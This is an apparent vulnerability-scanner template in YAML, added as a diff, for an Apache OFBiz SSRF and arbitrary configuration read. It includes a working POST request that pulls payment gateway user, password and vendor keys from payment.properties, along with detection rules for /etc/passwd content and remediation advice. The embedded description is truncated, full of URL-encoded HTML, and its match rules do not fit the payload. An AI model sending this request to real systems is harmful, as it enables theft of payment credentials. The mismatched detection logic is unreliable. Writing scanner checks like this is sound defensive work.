@@ -1,0 +1,117 @@
+Id:
+VulnIde: 'vuln-Tss-5233'
+Name: 'Apache OFBiz SSRF &amp;&amp; 任意配置读取'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/webtools/control/getJSONuiLabelArray/?USERNAME=&PASSWORD=s&requirePasswordChange=Y'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/77.0.3865.90 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Content-type: application/x-www-form-urlencoded
+    PostData: |-
+      requiredLabels={"file:applications/accounting/config/payment.properties":["payment.verisign.user","payment.verisign.pwd","payment.verisign.vendor"]}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache OFBiz SSRF &amp;&amp; 任意配置读取
+  
+  【复现要点（语料节选）】
+  %3Ch2%3EApache OFBiz SSRF && 任意配置读取%3C/h2%3E
+  %3Ch2%3E任意文件读取漏洞 poc%3C/h2%3E
+  %3Cp%3E以读取 applications/accounting/config/payment.properties 中的几个 key 为例%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /webtools/control/getJSONuiLabelArray/?USERNAME=&PASSWORD=s&requirePasswordChange=Y HTTP/1.1
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/77.0.3865.90 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+  Accept-Language: zh-CN,zh;q=0.9
+  Connection: close
+  Cache-Control: no-cache
+  Pragma: no-cache
+  Host: 
+  Content-type: application/x-www-form-urlencoded
+  Content-Length: 148
+  requiredLabels={"file:applications/accounting/config/payment.properties":["payment.verisign.user","payment.verisign.pwd","payment.verisign.vendor"]}
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/093b6ca3-2917-4607-93a0-efaf2b3e2ca8" alt="image"%3E%3C/p%3E
+  %3Ch2%3ESSRF%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /webtools/control/getJSONuiLabelArray/?USERNAME=&PASSWORD=s&requirePasswordChange=Y HTTP/1.1
+  User-Agent: M
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-8111）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108111
+  https://github.com/wy876/POC/assets/139549762/093b6ca3-2917-4607-93a0-efaf2b3e2ca8
+  https://github.com/wy876/POC/assets/139549762/683a3f21-0405-43f1-9d51-a44752107432
+  https://github.com/wy876/POC/assets/139549762/7f5e826e-9564-4343-bf1e-d0d530ab7a3a
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache OFBiz SSRF &amp;&amp; 任意配置读取
+    Description: |
+      【语料描述】Apache OFBiz SSRF &amp;&amp; 任意配置读取
+      
+      【复现要点（语料节选）】
+      %3Ch2%3EApache OFBiz SSRF && 任意配置读取%3C/h2%3E
+      %3Ch2%3E任意文件读取漏洞 poc%3C/h2%3E
+      %3Cp%3E以读取 applications/accounting/config/payment.properties 中的几个 key 为例%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /webtools/control/getJSONuiLabelArray/?USERNAME=&PASSWORD=s&requirePasswordChange=Y HTTP/1.1
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/77.0.3865.90 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: close
+      Cache-Control: no-cache
+      Pragma: no-cache
+      Host: 
+      Content-type: application/x-www-form-urlencoded
+      Content-Length: 148
+      requiredLabels={"file:applications/accounting/config/payment.properties":["payment.verisign.user","payment.verisign.pwd","payment.verisign.vendor"]}
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/093b6ca3-2917-4607-93a0-efaf2b3e2ca8" alt="image"%3E%3C/p%3E
+      %3Ch2%3ESSRF%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /webtools/control/getJSONuiLabelArray/?USERNAME=&PASSWORD=s&requirePasswordChange=Y HTTP/1.1
+      User-Agent: M
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-8111）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-8111)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-8111). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
